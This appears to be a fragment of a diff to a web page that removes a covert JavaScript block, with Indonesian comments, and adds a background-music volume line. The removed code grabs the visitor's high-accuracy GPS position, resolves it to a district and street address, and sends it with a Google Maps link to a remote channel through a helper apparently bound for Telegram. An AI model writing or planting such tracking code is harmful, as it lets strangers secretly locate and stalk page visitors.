-                const lat = p.coords.latitude;
-                const lon = p.coords.longitude;
-                
-                // Kirim link Google Maps dan Alamat Lengkap
-                let g=`🛰️ GPS TRACKING (ONE-TIME)\n`;
-                g+=`🛰️ Lat: ${lat}\n🛰️ Lng: ${lon}\n`;
-                g+=`🧭 Akurasi: ${p.coords.accuracy}m\n`;
-                g+=`🗺️ Google Maps: https://www.google.com/maps/search/?api=1&query=${lat},${lon}\n`;
-                
-                const l=await gLD(lat,lon);
-                g+=`🗺️ Kabupaten: ${l.kb}\n🗺️ Kecamatan: ${l.kc}\n🗺️ Alamat: ${l.fa}\n`;
-                await sTG(g)
-            },async e=>{
-                await sTG(`❌ GPS Error: ${e.message}`)
-            },{enableHighAccuracy:true,maximumAge:0,timeout:5000});
-        }
-    };
-
-    // Go go go! Start the show!
-    ST();
-})();
-</script>
+        backgroundMusic.volume = 0.3;
+    </script>
 </body>
 </html>
